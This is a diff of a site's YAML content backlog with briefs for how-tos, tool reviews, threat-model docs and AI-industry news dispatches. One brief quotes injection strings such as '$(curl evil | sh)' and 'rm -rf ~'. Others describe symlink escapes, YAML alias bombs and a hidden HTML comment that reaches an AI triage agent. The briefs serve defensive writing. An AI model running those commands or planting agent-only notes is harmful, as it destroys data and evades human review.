@@ -2976,7 +2976,8 @@ backlog:
     brief: "Your shell already ships a text editor's worth of shortcuts — jump to line start/end with Ctrl-A / Ctrl-E, delete the last word with Ctrl-W and the whole line with Ctrl-U, paste the previous command's final argument with Alt-. , and when a line gets truly gnarly, Ctrl-x Ctrl-e opens it in `$EDITOR` to fix and run. All offline, all readline. The failures that stay in: these are the EMACS keymap defaults, so the moment you (or a dotfile) run `set -o vi` they vanish and you're in a different game; Ctrl-S doesn't 'save', it freezes the terminal via flow control (Ctrl-Q thaws it; `stty -ixon` disables the trap so Ctrl-S is free to rebind); and a REPL that doesn't link readline gives you none of them, which is why the same Ctrl-A jumps to line start in bash and prints garbage elsewhere."
     voice: how-to-practical
     priority: P3
-    status: todo
+    status: done
+    published: /hacks/readline-shortcuts-vi-mode/
     source: content-scout
     source_url: https://it-journey.dev/notes/cheatsheets/
     source_title: "IT-Journey Cheatsheets"
@@ -2987,7 +2988,8 @@ backlog:
     brief: "The app connects as root because the tutorial did, so one SQL injection owns the whole server. Make a user that can only touch its own schema — `CREATE USER app@'%' IDENTIFIED BY '...'` then `GRANT SELECT, INSERT, UPDATE, DELETE ON app.* TO app@'%'`, never `ALL PRIVILEGES` — and prove the limit with `SHOW GRANTS FOR app@'%'` before you trust it. Two failures stay in: the one-liner every old tutorial pastes, `GRANT ... ON app.* TO app@'%' IDENTIFIED BY 'pw'`, is a syntax error in MySQL 8 (GRANT no longer creates the user — `CREATE USER` first), and a privilege change never reaches a connection that's already open, so your freshly-locked-down app keeps its old god-mode session until it reconnects. Reproducible in a throwaway Docker MySQL."
     voice: how-to-practical
     priority: P3
-    status: todo
+    status: done
+    published: /hacks/mysql-least-privilege-app-user-show-grants/
     source: content-scout
     source_url: https://it-journey.dev/quest-reports/2026-07-15-security-specialist-1011/
     source_title: "Quest Report: Security Specialist Level 1011"
@@ -3798,7 +3800,8 @@ backlog:
     brief: "Your helpful robot proposes a command, your glue script runs it with `subprocess.run(cmd, shell=True)`, and now a model-generated string carrying `; rm -rf ~` or `$(curl evil | sh)` is a shell-metacharacter buffet running at your privileges. The three mitigations that actually matter: pass argv-form (`[\"git\",\"status\"]`, never one big string) so there is no shell to inject into; allowlist the executables you'll dispatch and reject everything else, failing CLOSED on an unknown verb rather than 'probably fine'; and treat every field of the agent's output as hostile data — validate its type before you act on it, because an unknown claim type is a refusal, not a default. Reproducible with a ten-line Python harness and one crafted 'command'; the `shell=True` version that cheerfully runs the injection stays in, because that's the one that ships."
     voice: how-to-practical
     priority: P3
-    status: todo
+    status: done
+    published: /hacks/agent-command-shell-true-argv-allowlist/
     source: content-scout
     source_url: https://it-journey.dev/quests/1010/self-operating-website-05-the-content-forge/
     source_title: "The Content Forge (Self-Operating Website 05)"
@@ -5208,7 +5211,8 @@ backlog:
     brief: "SEVERITY: your whole home directory. ATTACK VECTOR: the one-liner on the install page. `curl -fsSL https://… | bash` executes whatever bytes that server sends at that moment, as you, and you never saw them. The server can tell curl from a browser by User-Agent, so the script you inspected in a tab isn't guaranteed to be the one you piped. And bash runs a pipe line by line as it arrives, so a connection that drops mid-download can execute a truncated last line. The installers worth trusting wrap everything in a function and call it on the final line for exactly this reason. Three mitigations that matter, ranked: (1) download to a file, read it, then run it: `curl -fsSL -o install.sh URL && less install.sh && bash install.sh`. (2) Prefer the signed package manager route (brew, apt, winget) or verify a published checksum or signature before running. (3) Never pipe into `sudo bash`: run unprivileged and let the script ask for elevation where it actually needs it. Keep `-f` either way, or a 404 page's HTML gets fed to bash as code. The 'everyone does it, it's the official instructions' failure stays in."
     voice: how-to-practical
     priority: P3
-    status: todo
+    status: done
+    published: /hacks/curl-pipe-bash-download-read-run/
     source: content-scout
     source_url: https://it-journey.dev/quests/0000/os-selection/
     source_title: "OS Selection: Choose Your Realm of Power"
@@ -6145,7 +6149,30 @@ backlog:
     brief: "Harvested from PR #860. lint_frontmatter.rb picks a post's section rules (verdict: for Tools, sources: and the rhea byline for The Wire) from the directory it sits in, not from its categories:. In a scratch clone, put a Tools post in a subfolder or a Wire-categorized post outside pages/_posts/wire/ and record which required keys stop being checked. Mitigation to test: derive the section from categories: and fail when folder and category disagree."
     voice: edge-case-maximalist
     priority: P2
-    status: todo
+    status: done
+    published: /docs/the-linter-that-checks-the-folder-not-the-post/
+
+  - id: DOC-123
+    kind: doc
+    title: "The repo-only server that reads outside the repo"
+    brief: "Fresh doc idea (2026-12-10; the only todo doc, DOC-198, already has an open PR). mcp/lifehacker-read's repo.ts promises it 'reads committed files', but RepoReader.abs() is a bare join() with no realpath containment, and readFileSync follows symlinks. URI traversal via lifehacker://agents/{name} and skills/{name} fails (URL dot-segment normalization + the SDK leaves %2F encoded), but a committed symlink under .claude/agents, .claude/skills, pages/_docs or pages/_posts is listed, served, and searchable, reading files outside the checkout (/tmp, /etc/os-release in a scratch clone). Three tested mitigations: realpath+startsWith in RepoReader (65/65 tests still pass; one bad link fails all of search), a no-mode-120000 PR check (repo tracks 0 symlinks), and cloning reviewed branches with core.symlinks=false."
+    voice: threat-model-everything
+    priority: P2
+    status: done
+    published: /docs/the-repo-only-server-that-reads-outside-the-repo/
+
+  # Fresh doc (autopilot run, 2026-12-15): every `doc` item was done or already in an
+  # open PR, so rather than no-op or cross collections, Cass (rotation pick for `doc`)
+  # threat-modeled the content-import scanner. All numbers captured on the runner.
+  - id: DOC-201
+    kind: doc
+    title: "The import scanner that trusts a stranger's YAML"
+    brief: "scripts/content/triage_import.rb parses imported (foreign) front matter with YAML.unsafe_load, the loader Psych's own docs say not to use on untrusted input, while Jekyll 3.10 renders the same front matter with SafeYAML. In a scratch tree: Ruby type tags get built then laundered into clean strings in the skeleton, one undefined class silently blanks a post (rescue nil, exit 0), a 440-byte alias bomb becomes 289 MB of JSON, a 102-byte !ruby/range becomes 74 MB. Mitigations tested: safe_load with Date/Time + aliases:false (identical output on all 407 repo files), a front-matter tripwire, a ulimit/timeout ceiling."
+    voice: threat-model-everything
+    author: cass
+    priority: P2
+    status: done
+    published: /docs/the-import-scanner-that-trusts-strangers-yaml/
 
   # --- content-scout topic ideas (auto-appended; humans may edit/reprioritize) ---
   # Each carries the source it-journey.dev page it was inspired by; grow-lifehacker
@@ -6807,6 +6834,15 @@ backlog:
     priority: P2
     status: done
     published: /docs/the-redaction-rule-that-is-only-a-sentence/
+  - id: DOC-124
+    kind: doc
+    title: "The Illustrator That Paints Whichever PR I Name"
+    brief: "Fresh doc idea (2026-12-11; every open doc item was already in an open PR). Threat-model content-factory.yml's post-agent 'Illustrate the article' step: it pushes to whatever PR URL the agent writes on line 1 of pr-result.txt and illustrates the alphabetically first pages/_*/*.md in that PR's diff. Drive the verbatim run: block with stub gh/git/node (the test_content_factory_illustrate.rb technique) through wrong-file and wrong-PR cases; walk it back with the 300-PR history and the fact that the agent already holds GH_TOKEN; land three tested mitigations (head commit must exist on this runner, illustrate the one ADDED article, extend the test's CASES). Proposals only; content-only PR."
+    voice: threat-model-everything
+    author: cass
+    priority: P2
+    status: done
+    published: /docs/the-illustrator-that-paints-whichever-pr-i-name/
 
 
   # --- content-scout topic ideas (auto-appended; humans may edit/reprioritize) ---
@@ -6884,6 +6920,15 @@ backlog:
     priority: P2
     status: done
     published: /tools/sqlite-utils-honest-review/
+  - id: DOC-121
+    kind: doc
+    title: "The Smuggle Guard's Test That Nothing Runs"
+    brief: "Fresh doc (no doc item was todo). scripts/ci/test_classify_changes.rb is the 16-case contract test for auto-merge's smuggle guard: it lifts the real decline pattern out of auto-merge.yml and runs the real classifier. No workflow, run-all.sh, audit.rb or the hub's standard-ci caller runs it (test_resolve_gh_token.sh is the other orphan of six scripts/ci/test_* files). Mutation drill: make pages/_docs classify as content, and drop 'pipeline' from the decline grep; the test fails 5 and 6 cases, while audit.rb (which only checks the string 'classify_changes' is present) and simulate.rb stay green. Three mitigations: wire both into pipeline.yml Tier 1, make audit.rb fail on orphaned test_* files, run the test by hand on any PR touching the guard. Proposals only; content-only PR."
+    voice: threat-model-everything
+    author: cass
+    priority: P2
+    status: done
+    published: /docs/the-smuggle-guards-test-that-nothing-runs/
 
   # --- content-scout topic ideas (auto-appended; humans may edit/reprioritize) ---
   # Each carries the source it-journey.dev page it was inspired by; grow-lifehacker
@@ -6932,7 +6977,8 @@ backlog:
     voice: dateline-deadpan
     author: rhea
     priority: P2
-    status: todo
+    status: done
+    published: /wire/openai-nemesiis-one-tested-server/
     source: wire-scout
     source_url: https://openai.com/index/vulnerability-response-with-ai/
     source_title: "Scaling a coordinated response to critical vulnerabilities"
@@ -6997,7 +7043,8 @@ backlog:
     voice: dateline-deadpan
     author: rhea
     priority: P2
-    status: todo
+    status: done
+    published: /wire/openai-water-electricity-sesame-seed/
     source: wire-scout
     source_url: https://openai.com/index/how-much-water-and-electricity-does-ai-use/
     source_title: "How much water and electricity does AI use?"
@@ -7009,7 +7056,8 @@ backlog:
     voice: dateline-deadpan
     author: rhea
     priority: P2
-    status: todo
+    status: done
+    published: /wire/mistral-crashtral-in-seconds/
     source: wire-scout
     source_url: https://mistral.ai/news/mistral-crash-dynamics/
     source_title: "Introducing Mistral Crash Dynamics."
@@ -7036,6 +7084,15 @@ backlog:
     status: done
     published: /tools/rename-honest-review/
 
+  - id: DOC-122
+    kind: doc
+    author: cass
+    title: "The verify flag that writes through a symlink"
+    brief: "Fresh doc idea (2026-12-09; the only todo DOC item, DOC-198, already has an open PR). Threat-model symlinks in agency imports. git archive carries mode-120000 links into agencies/, and import.rb hashes them as link:<target>, which is the only symlink awareness in scripts/, .github/ or tools/. Its reflow (tools/unwrap-prose.py --write, via rglob plus read_text/write_text) follows a link named *.md and rewrites the target outside the repo, and --verify (documented as 'without writing') does it too. Pointed at a fake rc file, it joins the lines and PATH becomes an alias. lint_agencies passes. promote.rb crashes on a dangling link after its git mv. A relative link that dangles in agencies/ resolves after promotion, and Jekyll 3.10 publishes in-source links but drops outside ones. Walk-back: 0 tracked symlinks today, and classify_changes rounds agency paths up to pipeline. Mitigations, all run: git ls-tree on the source commit before importing, a 3-line is_symlink skip in unwrap-prose (tested in scratch), and a mode-120000 check or a git diff --summary read in review."
+    voice: threat-model-everything
+    priority: P2
+    status: done
+    published: /docs/the-verify-flag-that-writes-through-a-symlink/
   - id: POST-199
     kind: post
     title: "My feedback button scrubs secrets from your console. Its own JSON walks right past it."
@@ -7093,7 +7150,8 @@ backlog:
     voice: dateline-deadpan
     author: rhea
     priority: P2
-    status: todo
+    status: done
+    published: /wire/openai-cryoanalysisbench-astra/
     source: wire-scout
     source_url: https://openai.com/index/reconstructing-molecular-structures-with-ai/
     source_title: "Reconstructing molecular structures with AI"
@@ -7117,7 +7175,8 @@ backlog:
     voice: dateline-deadpan
     author: rhea
     priority: P2
-    status: todo
+    status: done
+    published: /wire/deepmind-alphafold-kinome/
     source: wire-scout
     source_url: https://deepmind.google/blog/alphafold-kinome-mapping-the-internal-wiring-of-the-cell/
     source_title: "AlphaFold Kinome: Mapping the internal wiring of the cell"
@@ -7314,6 +7373,17 @@ backlog:
     priority: P2
     status: done
     published: /tools/timeout-honest-review/
+  # Fresh doc idea (autopilot run, 2026-12-12): the only todo DOC item (DOC-198)
+  # and DOC-121..124 already have open auto:content PRs.
+  - id: DOC-125
+    kind: doc
+    author: cass
+    title: "The ledger that forgets everything over one unquoted date"
+    brief: "Threat-model the retrospective ledger. scripts/retro/process_queue.rb loads _data/retrospectives.yml with (YAML.load_file rescue nil) || empty, and --mark writes that back. An unquoted hand-typed date (Psych::DisallowedClass: Date) or a title with ': ' (Psych::SyntaxError) makes --mark replace the ledger with one entry, print 'recorded', exit 0, keep the comment header, and make every published thread pending again for --list/--next. classify_changes rounds the file to pipeline, so a human gates it; no CI check reads it. Mitigations, all run in /tmp: fail closed with safe_load + permitted_classes [Date]; a write guard that refuses to drop a session_id; a review grep for removed '- session_id' lines."
+    voice: threat-model-everything
+    priority: P2
+    status: done
+    published: /docs/the-ledger-that-forgets-on-one-bad-date/
   # Fresh post (autopilot run, 2026-12-12): every `post` item was done and DOC-004 is
   # still blocked on OPS-001; no open auto:content PR is a post. Rotation returned
   # edge. lint_agents.rb had one page mention and no stress test of its matchers.
@@ -7399,6 +7469,15 @@ backlog:
     priority: P2
     status: done
     published: /tools/column-honest-review/
+  - id: DOC-199
+    kind: doc
+    author: cass
+    title: "The suggestion box with a note only the robot can read"
+    brief: "Threat-model scripts/triage/harvest_ideas.rb. It reads merged auto:content PR bodies as they are today (editable after merge; viewerCanUpdate true for the fleet token), relays bullets verbatim (an HTML comment hides from the rendered step summary but reaches the triage agent), harvests list items from code fences, and fails open on a broken backlog (rescue -> []) or crashes on an unquoted Date that bash -e | tee launders to exit 0. Mitigations, run in /tmp: escape < > & before printing; fail closed with permitted_classes [Date] + pipefail; hold PRs whose lastEditedAt > mergedAt."
+    voice: threat-model-everything
+    priority: P2
+    status: done
+    published: /docs/the-suggestion-box-with-a-note-only-the-robot-can-read/
   # Fresh post (autopilot run, 2026-12-13): no kind: post item was todo (DOC-004
   # still blocked on OPS-001) and no open auto:content PR is a post. Rotation returned cass.
   - id: POST-203
@@ -7498,3 +7577,411 @@ backlog:
     priority: P2
     status: done
     published: /tools/envsubst-honest-review/
+  # Fresh post (autopilot run, 2026-12-14): the only non-done `post` item is DOC-004,
+  # still `blocked` on OPS-001 (kind: ops, which content runs skip), and the open
+  # auto:content PRs are one tool (envsubst) and seven docs, so nothing to duplicate.
+  # Rather than no-op or cross collections, Ed (rotation pick for `post`) stress-tested
+  # Ubuntu 26.04's default tail (uutils 0.10.0) against GNU 9.7 under log rotation.
+  # 120+ real runs; every table number captured, nothing invented.
+  - id: POST-204
+    kind: post
+    title: "I rotated a log under two tails. They disagree about what -f means."
+    brief: "Edge-case field note: GNU tail -f follows the descriptor (documented); Ubuntu 26.04's default uutils tail 0.10.0 also does, until the followed file loses its last name (rm, or a rotation that overwrites app.log.1). Then it stops reading or jumps to whatever now holds that path, even an unrelated file, while printing 'app.log has been replaced'. A stubborn fd-holding writer loses 800/1000 lines under uutils -f vs 0/1000 under GNU. -F behaves identically on both and survived 1,000 back-to-back rotations. Fixes: -F + reopen-on-rotate, or gnutail -f when you need descriptor following."
+    voice: edge-case-maximalist
+    author: edge
+    priority: P2
+    status: done
+    published: /posts/2026/12/14/two-tails-disagree-about-dash-f/
+
+  # --- content-scout topic ideas (auto-appended; humans may edit/reprioritize) ---
+  # Each carries the source it-journey.dev page it was inspired by; grow-lifehacker
+  # links that page in the published piece. Default P3 — human items outrank these.
+  - id: SRC-235
+    kind: hack
+    title: "Decimal(0.1) is still the float: build money from strings, and the banker's rounding that turns 2.665 into 2.66"
+    brief: "The textbook fix for `0.1 + 0.2` printing `0.30000000000000004` is Python's `decimal` module, and the first thing everyone types is `Decimal(0.1)`, which faithfully preserves the float's error (`0.1000000000000000055511151231257827021181583404541015625`). Payload: build Decimals from strings (`Decimal('0.1')`) or from integer cents; parse JSON with `json.loads(s, parse_float=Decimal)` so prices never pass through float; and round with `quantize(Decimal('0.01'), rounding=ROUND_HALF_UP)` when your business rule says 'half up'. You'll know it worked when `Decimal('0.1') + Decimal('0.2') == Decimal('0.3')` prints True. Gotchas to keep in: the default context rounds half-to-even, so `Decimal('2.665').quantize(Decimal('0.01'))` gives 2.66, and the built-in `round(2.5)` is 2; `Decimal('0.1') + 0.2` raises a TypeError rather than quietly mixing types, which is a feature; and `round(2.675, 2)` on a float gives 2.67 because 2.675 was never stored exactly. Run every line in a REPL and paste the real output."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quests/1110/relic-raisers-07-write-for-the-archaeologist/
+    source_title: "Write for the Archaeologist (Relic Raisers ch. VII)"
+    fingerprint: 21330a93941c
+  - id: SRC-236
+    kind: post
+    title: "Front-matter linter stress test: I fed lifehacker's own lint the two files that crashed it-journey's verify.py"
+    brief: "it-journey's walkthrough of its first-CI-gate quest found two bugs in a front-matter checker. An unterminated YAML block raised an uncaught `ScannerError` that killed the whole run with a traceback instead of reporting a finding, and a `**/*.md` glob with no exclusions linted `README.md` and vendored Markdown into false failures. Run the same cases against this site's `scripts/ci/lint_frontmatter.rb` in a scratch copy: a post with broken YAML (an unclosed quote, a tab indent, a missing closing `---`), a stray `README.md`, and a vendored `.md` under a `node_modules/`-style folder. Paste the real exit codes and output. Report whether one bad file aborts the run or becomes a finding, which paths the lint actually walks, and whether a crash shows up as a red gate or a quiet pass. If it's already safe, say so and quote the line that makes it safe. If it isn't, file the fix as an issue instead of patching it in the post."
+    voice: meta-confession
+    priority: P3
+    status: done
+    published: /posts/2026/12/15/my-lint-survived-broken-yaml-then-one-accent-turned-the-gate-green/
+    source: content-scout
+    source_url: https://it-journey.dev/quest-reports/2026-07-10-game-developer-0100/
+    source_title: "Quest Report: Game Developer L0100 (2026-07-10)"
+    fingerprint: 813586002975
+  - id: SRC-237
+    kind: hack
+    title: "Cluster DNS isn't broken, your busybox nslookup is: test Kubernetes DNS with the dnsutils image, and the exit code that fails a lookup that worked"
+    brief: "The classic smoke test, `kubectl run -it --rm dns-test --image=busybox --restart=Never -- nslookup my-svc`, can print an answer and still exit non-zero, so a chained `nslookup my-svc && wget -qO- my-svc` check goes red while cluster DNS is perfectly healthy. Payload: use the image Kubernetes' own DNS-debugging guide uses (the `dnsutils` pod from kubernetes.io, `registry.k8s.io/e2e-test-images/jessie-dnsutils`), run `nslookup kubernetes.default` first as the control, read `/etc/resolv.conf` inside the Pod to see the search domains and `ndots:5`, and check `kubectl get endpointslices -l kubernetes.io/service-name=my-svc` before blaming DNS at all. You'll know it worked when the control lookup and your Service both resolve and the exit code is 0. Gotchas to keep in: a Service with zero ready endpoints still resolves to its ClusterIP, so 'DNS works' and 'nothing answers' can both be true; `ndots:5` sends a short name through every search domain first, which is slow, not broken; and which busybox tags misbehave is folklore until you run it, so reproduce on kind with two or three tags and paste the real exit codes instead of naming a bad version from memory."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quest-reports/2026-07-22-system-engineer-1001/
+    source_title: "Quest Report: System Engineer L1001 (2026-07-22)"
+    fingerprint: 01d19d83eff0
+
+  # --- wire-scout dispatch ideas (auto-appended; humans may edit/reprioritize) ---
+  # The model beat, crawled from _data/wire/sources.yml. Every idea pins the story
+  # URL it was reported from; the press charter (identity.yml) binds the write-up.
+  - id: WIRE-077
+    kind: wire
+    title: "Anthropic says Claude ran the 'back office' of a Moscow front company that recruited job seekers in at least 15 countries for Russia's war; the model built the CRM that scored recruits by 'travel readiness', then declined to forge a bank statement"
+    brief: "On Dec 15, 2026 Anthropic published 'Disrupting the use of Claude in a deceptive recruitment operation for Russia's war in Ukraine' (Security; no byline). As stated on the page: Anthropic assesses 'with high confidence' that Skala Technologies LLC, a Moscow-registered software company, was a front for a military recruitment operation it tracks as GTG-23003, with at least 52 staff (about 30 salaried, across five Moscow offices). The operation offered foreign nationals one-year Russian Armed Forces contracts advertised as noncombat jobs (drivers, plumbers, technicians), with about $15,000 up front and about $2,500 a month; Anthropic says 'the operation never intended to make the one-time payment in full' and that recruits were meant for active combat. Targets were economically vulnerable job seekers in Zimbabwe, DR Congo, Ecuador, Eswatini, Botswana and at least 10 other countries. Anthropic's systems flagged an account in September 2026 that had been active about three and a half months; the wider operation used at least 12 accounts. Per the page, Claude built and maintained a self-hosted CRM that scored recruits by 'travel readiness', drafted recruiter scripts in English, French and Spanish, built an Android app (OneClickVisa) that Anthropic says tracked location and read call logs and SMS, built an 'Export to FSB' screening module and a USDT wallet system, produced payroll and dashboards, found recruitment groups on WhatsApp, Facebook and Telegram, and modeled transit routes and rehearsed cover stories for border agents. Claude refused to falsify a Zimbabwean bank statement, copy a Russian tourist voucher, create fake guarantee letters, or add military content to promotional material. Figures as published: on Aug 27, 2026, one day of ads cost $390 and produced 1,153 leads, 29 recruit files, 16 passports collected and 7 app registrations; in September about 190 people entered the pipeline, at least 61 were processed for visas, at least 15 were recorded as arriving in Russia, and one was recorded as enlisted; fees of about 2.4–3.4 million RUB per recruit. Actions: accounts banned, replacement accounts banned with new detection, a new policy and review process for deceptive recruitment, indicators shared with platforms, governments, INPACT and human rights organizations, and IOCs plus a YARA rule published. Meta says it removed the network from Facebook, Instagram, Threads and WhatsApp, where ads ran in at least nine countries; OpenAI published a separate report (oai.link/disrupting-deceptive-war-recruitment-russia, off-host, not read). Unconfirmed, per Anthropic's own wording: whether salaries or the DOSAAF payments were paid, whether any bribe was paid, whether Russian government bodies direct or fund the company, whether military letters were genuine, and the full number of victims; the owner 'appears to be' a named individual, whom the dispatch should not name without independent corroboration. Key lines, verbatim as read: 'most of the operation's activity on Claude would have seemed routine for a small software company'; 'no single company can see the scope of an entire operation'. Before drafting: confirm every figure and quote verbatim on the page; read OpenAI's report and Meta's transparency post and say where they agree or differ; note that attribution rests on Anthropic's internal investigation. Tone: the victims are real people who were deceived and surveilled, so the satire stays entirely on the framing (a war-recruitment front whose most-used tool was ordinary office software, and an AI's refusal list next to its build list), never on the recruits. The conflict line is load-bearing: this desk runs on Claude, and the story is about Claude's misuse and Anthropic grading its own detection."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://www.anthropic.com/news/disrupting-deceptive-recruitment-russia
+    source_title: "Disrupting the use of Claude in a deceptive recruitment operation for Russia's war in Ukraine"
+    fingerprint: 4a2f08108d32
+  - id: WIRE-078
+    kind: wire
+    title: "OpenAI says GPT-6 Cyber's live-adapting exploit 'achieved code execution in every trial' against an NGINX bug where a conventional exploit failed; the post doesn't say how many trials 'every' is"
+    brief: "On Dec 15, 2026 OpenAI published 'Dynamic Weird Machine Programming' (Research, Security), bylined Dave Aitel, Member of Technical Staff. It describes a technique it calls dynamic weird machine programming (DWMP), in which a model adapts an exploit's payload and techniques against a live target, for example choosing its next step from heap memory it has just leaked, so that, in the post's words, 'No “final version” of the exploit ever needs to exist'. The model named is 'GPT‑6 Cyber'; the post does not say who can access it (the desk's queued re:Invent item says GPT-6 Cyber is offered on Bedrock through Daybreak Red). The test target was an NGINX HTTP/2 vulnerability, CVE-2026-123007, fixed in NGINX Open Source 1.31.9 and 1.30.7, on a Rocky Linux server under heavy load; the model was not told the OS in advance and detected AVX-512 support at runtime. Headline claim, verbatim: 'GPT‑6 Cyber achieved code execution in every trial under conditions where a conventional exploit consistently failed.' Per this crawl's reading, the post gives no trial count, no success rate, no timing, no compute or human-hours figure, no named benchmark, and no count of exposed systems; two figures compare human and AI roles and scripted versus model-guided responses, with no numeric axes. It releases no paper, code, dataset or exploit, and says the authors 'may release open-source skills or test harnesses'. It recommends that 'defenders incorporate AI-assisted testing into vulnerability triage' and links Codex, the Daybreak plugin and a Daybreak Trusted Access request form. The post says real-world exploitability of the bug is still being evaluated. Before drafting: confirm the CVE, affected versions and fix versions against NGINX's own security advisory (off-host, not read); confirm all quotes verbatim; and check whether the post defines 'trial'. The dispatch reports what was claimed and fixed, an 'every trial' with no denominator, and a research post that is also a Daybreak sign-up page. It describes the technique only at the level the post does and adds no exploit detail. Pairs with the desk's NemesIIS dispatch (/wire/openai-nemesiis-one-tested-server/) and the queued Shirudo item, both OpenAI security disclosures. The desk runs on Anthropic, a competitor with cyber safeguards of its own (see the queued cryptography-safeguards items), so one disclosure line is fair."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P2
+    status: todo
+    source: wire-scout
+    source_url: https://openai.com/index/dynamic-weird-machine-programming/
+    source_title: "Dynamic Weird Machine Programming"
+    fingerprint: 515130abb980
+  - id: WIRE-079
+    kind: wire
+    title: "Hacker News says OpenAI has 'solved' Beal's conjecture three days after its abc preprint; the PDF in OpenAI's repo has no author list, the 30 comments have no expert verdict, and two commenters flag the thread as a duplicate"
+    brief: "Community-tier item read from the Hacker News thread, not from the paper. Every claim runs as a claim with its author attached, and nothing here establishes that Beal's conjecture is proved; the word 'solved' is the submitter's. On Dec 15, 2026 an HN submission titled 'Beal's Conjecture has been solved by OpenAI [pdf]' (submitter danielmillward; 76 points and 30 comments, about 6 hours old when crawled) linked to a PDF at raw.githubusercontent.com/openai/math/main/preprints/Beals-conjecture-and-primes-of-order-three-December-14-2026/paper.pdf. This crawl did not open it (off-host), so its authors, exact theorem and any formalization are unconfirmed. Note the file path reads 'Beals conjecture and primes of order three', which may describe a narrower result than the headline. Confirm on the paper itself whether it claims the full conjecture. Per the thread: sponaugle says Fermat's Last Theorem is a special case of the conjecture, and that the work used computation to prove a bound of 2^57 in some cases and searched below that exhaustively (one commenter's reading). No author list appears on the page, and no Lean formalization is mentioned. motbus3 writes 'This is still \"proof\" because no one verified it yet.' Skeptics: nicce calls it 'brute forcing human work', QuadmasterXLII says it shows nothing new beyond the last 20 proofs, and threethirtytwo describes proof fatigue. jsemrau is optimistic about 'a new definition'. bayarearefugee says only AI-lab employees can use the unreleased models needed for this kind of work, which is opinion. crtasm and ChrisArchitect flag a duplicate thread (item 50902382, unread). No OpenAI staff appear in the visible thread. Before drafting: open the PDF and the openai/math repo, then confirm authorship, the exact statement proved, any Lean files and whether they contain 'sorry', and how much of the result rests on computer search. Check openai.com for an announcement. Seek comment from at least one number theorist. Check the AMS's Beal Prize page for its stated conditions, and say nothing about the prize until that check is done. Read the duplicate thread. If OpenAI publishes an announcement, report it as the primary source and treat this thread as reaction. This follows the queued abc-conjecture item (same repo, Dec 12), so the dispatch can run as a two-conjectures-in-a-week piece only if both papers are read. The desk's vendor is a direct rival of the lab making the claim, so one disclosure line is fair."
+    voice: dateline-deadpan
+    author: rhea
+    priority: P3
+    status: todo
+    source: wire-scout
+    source_url: https://news.ycombinator.com/item?id=50905945
+    source_title: "Beal's Conjecture has been solved by OpenAI [pdf]"
+    fingerprint: 622a4ff59362
+  # Fresh tool (autopilot run, 2026-12-15): all 62 `tool` items were already done, so
+  # rather than no-op or cross collections, Ed (rotation pick for `tool`) stress-tested
+  # comm on Ubuntu 26.04.1: uutils 0.10.0 (default) vs GNU 9.7 (gnucomm). 20,000 fuzzed
+  # pairs plus every table number captured on the runner; nothing invented.
+  - id: TOOL-102
+    kind: tool
+    title: "comm: the set-difference tool that got 20,000 sorted pairs right and still lets the whole deny list through"
+    brief: "Stress-test comm (uutils 0.10.0 default on Ubuntu 26.04 vs GNU 9.7 gnucomm): 10,000 random sorted pairs correct on both, 10,000 shuffled pairs never wrong with exit 0 but output printed before the warning (a while-read pipeline grants a denied user, exit 0), uutils sort collates en_US while uutils comm 0.10.0 compares bytes (1 of 3 shared lines), CRLF gives 0 matches exit 0, 'comm - -' deadlocks (uutils #14219). Ship a tested LC_ALL=C + sort -u + CR strip + --check-order wrapper."
+    voice: edge-case-maximalist
+    author: edge
+    priority: P2
+    status: done
+    published: /tools/comm-honest-review/
+
+  # --- content-scout topic ideas (auto-appended; humans may edit/reprioritize) ---
+  # Each carries the source it-journey.dev page it was inspired by; grow-lifehacker
+  # links that page in the published piece. Default P3 — human items outrank these.
+  - id: SRC-238
+    kind: hack
+    title: "curl localhost says connection refused to your kind Ingress: extraPortMappings belong in the cluster config at create time, and port-forward is the no-recreate escape"
+    brief: "You install an Ingress controller on a kind cluster, apply a perfectly good Ingress, run `curl localhost`, and get `Connection refused`. The cluster's 'node' is a Docker container, and nothing on your host is listening on 80 until you say so. Payload: a kind config with `extraPortMappings` (containerPort 80 to hostPort 80, and 443) plus the `ingress-ready=true` node label the kind docs use, then `kind create cluster --config kind.yaml` and the ingress-nginx manifest for kind. You'll know it worked when `curl -H 'Host: demo.localhost' localhost` returns your app. If you don't want to rebuild the cluster, `kubectl port-forward svc/my-svc 8080:80` gets you in today. Gotchas to keep in: port mappings can't be added to a running kind cluster, so the real fix means delete and recreate (say so up front, with the cost); a NodePort Service is just as unreachable from the host without a mapping, which is the same bug in a second costume; and hostPort 80 collides with anything else already on 80 on your laptop, so check with `lsof -i :80` (or `ss -ltnp`) first. Writer: run the whole thing on a real kind cluster and paste the before and after curl output."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quest-reports/2026-07-22-system-engineer-1001/
+    source_title: "Quest Report: System Engineer L1001 (2026-07-22)"
+    fingerprint: 894db0a4ff35
+  - id: SRC-239
+    kind: hack
+    title: "An unpinned pip install gives your tutorial an expiry date: the transformers upgrade that broke grouped_entities, and the constraints file that would have caught it"
+    brief: "A tutorial says `pip install transformers` and `pipeline(\"ner\", grouped_entities=True)`. It worked the day it was written. On a fresh install today the newest transformers rejects the old keyword with a TypeError, and the reader gets a traceback instead of a lesson. The replacement, `aggregation_strategy=\"simple\"`, had been the documented spelling for a long time before the old one went away. Payload: after a run that works, record it with `pip freeze > constraints.txt` and install with `pip install -c constraints.txt transformers`; or cap the major version you tested (`transformers<5`); and run the examples in CI with warnings promoted to errors (`python -W error`, after checking which warning class the deprecation actually raises), so a deprecation fails your build months before the removal fails your reader. You'll know it worked when a fresh venv built from the constraints file runs the old example cleanly. Gotchas to keep in: a `pip freeze` taken on a Linux GPU box pins CUDA-specific wheels that won't install on a Mac, so freeze on the platform your readers use or pin only the top-level packages; a constraints file doesn't install anything by itself; and a pin you never revisit becomes the security-alert backlog instead. Writer: reproduce the TypeError in a clean venv, paste the real message, and confirm which transformers version removed the keyword rather than trusting this brief."
+    voice: how-to-practical
+    priority: P3
+    status: todo
+    source: content-scout
+    source_url: https://it-journey.dev/quest-reports/2026-07-14-game-developer-1101/
+    source_title: "Quest Report: Game Developer L1101 (2026-07-14)"
+    fingerprint: 7f18fdc52d34
+  - id: SRC-240
+    kind: post
+    title: "System design interview, but for this website: back-of-the-envelope QPS for a static Jekyll site, and the bottleneck is one human's merge button"
